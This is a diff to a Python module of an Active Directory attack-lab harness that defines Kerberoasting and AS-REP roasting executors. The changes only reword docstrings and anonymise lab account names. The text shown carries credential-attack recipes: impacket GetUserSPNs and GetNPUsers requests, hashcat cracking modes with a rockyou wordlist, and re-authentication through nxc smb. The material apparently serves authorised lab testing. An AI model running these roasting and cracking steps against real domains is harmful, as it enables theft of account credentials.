@@ -18,7 +18,7 @@ Non-mutating: no AD object is created or changed, so there is no rollback. The
 offline crack is gated (opt-in, #66120): a denied gate yields an incomplete
 receipt the harness reads as ``inconclusive``, never a fabricated proof.
 
-Scoring identities (ad-lab-harness ``truth/GOAD-proof.json``): KERBEROAST keys on
+Scoring identities (the operator-supplied proof-truth facet): KERBEROAST keys on
 ``{domain, principal}`` (the cracked SPN account must be in the vulnerable set);
 ASREP keys on ``{domain}`` (domain-level anchor). The ``target_identity`` of each
 subclass produces exactly those attributes.
@@ -288,7 +288,7 @@ class KerberoastExecutor(_RoastExecutor):
     _nxc_roast_flag = "--kerberoasting"
     _hash_name = "$krb5tgs$"
     recipe_ref = ("#66146 KERBEROAST = impacket-GetUserSPNs -request -> $krb5tgs$ "
-                  "-> hashcat -m 13100 rockyou -> reauth nxc smb (PROVED jon.snow)")
+                  "-> hashcat -m 13100 rockyou -> reauth nxc smb (lab-proved)")
 
     def _roast_argv(self, ctx, principal, op_target, op_extra) -> list[str]:
         argv = ["impacket-GetUserSPNs", op_target, "-dc-ip", ctx.config.dc_ip,
@@ -312,7 +312,7 @@ class ASREPExecutor(_RoastExecutor):
     _nxc_roast_flag = "--asreproast"
     _hash_name = "$krb5asrep$"
     recipe_ref = ("#66146 ASREP = impacket-GetNPUsers -request -> hashcat -m 18200 "
-                  "-> reauth (PROVED brandon.stark + missandei)")
+                  "-> reauth (lab-proved)")
 
     def _roast_argv(self, ctx, principal, op_target, op_extra) -> list[str]:
         # -request roasts the DONT_REQ_PREAUTH accounts; hashcat output format.
